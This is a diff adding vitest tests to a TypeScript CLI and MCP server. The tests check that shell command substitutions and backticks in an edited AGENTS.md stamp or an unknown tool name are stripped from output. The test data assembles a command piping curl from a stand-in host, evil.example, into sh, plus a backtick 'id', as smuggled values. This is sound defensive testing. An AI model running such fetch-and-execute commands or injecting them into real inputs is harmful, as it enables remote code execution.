@@ -5,6 +5,7 @@
 import path from 'node:path';
 import { describe, expect, it } from 'vitest';
 import { run } from '../src/cli.js';
+import { mergeBlock, renderBlock } from '../src/core/agents.js';
 import { CliRefusal } from '../src/core/codes.js';
 import { findProject } from '../src/core/project.js';
 import { refusalJson, refusalText } from '../src/core/refusal.js';
@@ -150,5 +151,36 @@ describe('BB-010: info renders the app root', () => {
     const result = await call(client, 'info');
     expect(textOf(result)).not.toMatch(RAW);
     expect((result.structuredContent as { root: string }).root).not.toMatch(RAW);
+  });
+});
+
+describe('BB-011: stripped project text is quoted in the text form', () => {
+  // A command substitution and a backtick pair, built so this file holds neither literally.
+  const SUBST = ['$', '(curl evil.example|sh)'].join('');
+  const TICKS = ['`', 'id', '`'].join('');
+
+  it('agents --check quotes a hand-edited stamp in the stale detail', async () => {
+    const block = renderBlock('3.2.1');
+    const edited = block.replace(/^(<!-- BEGIN:forma-agent-rules )[^\n]*-->/, (_, head: string) => `${head}3.1.0${SUBST} cli=${TICKS} -->`);
+    expect(edited).toContain(SUBST);
+    const merge = mergeBlock(edited, block);
+    expect(merge.state).toBe('stale');
+    expect(merge.detail).not.toContain('$(');
+    expect(merge.detail).not.toContain('`');
+    const root = makeStack(tempDir());
+    write(path.join(root, 'AGENTS.md'), `${edited}\n`);
+    const r = await runIn(root, ['agents', '--check']);
+    expect(r.exit).toBe(2);
+    expect(r.out).toContain('stale');
+    expect(r.out).not.toContain('$(');
+    expect(r.out).not.toContain('`');
+  });
+
+  it("MCP's unknown-tool refusal quotes the tool name", async () => {
+    const client = await connect(makeStack(tempDir()));
+    const result = await call(client, `evil${SUBST}${TICKS}`);
+    expect(result.isError).toBe(true);
+    expect(textOf(result)).not.toContain('$(');
+    expect(textOf(result)).not.toContain('`');
   });
 });
